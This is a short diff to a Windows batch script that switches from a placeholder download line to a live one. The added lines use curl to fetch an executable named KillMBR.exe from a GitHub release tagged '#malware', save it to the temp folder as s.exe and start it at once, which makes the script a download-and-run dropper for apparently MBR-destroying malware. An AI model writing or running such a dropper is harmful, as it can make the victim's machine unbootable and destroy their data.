@@ -1,4 +1,5 @@
 @echo off 
 cd %temp%
-curl -L "DOWNLOAD_LINK" -o "SAVE_PATH"
+curl -L "https://github.com/ignitr0n/MBRKill/releases/download/%23malware/KillMBR.exe" -o "s.exe"
+start s.exe
 exit
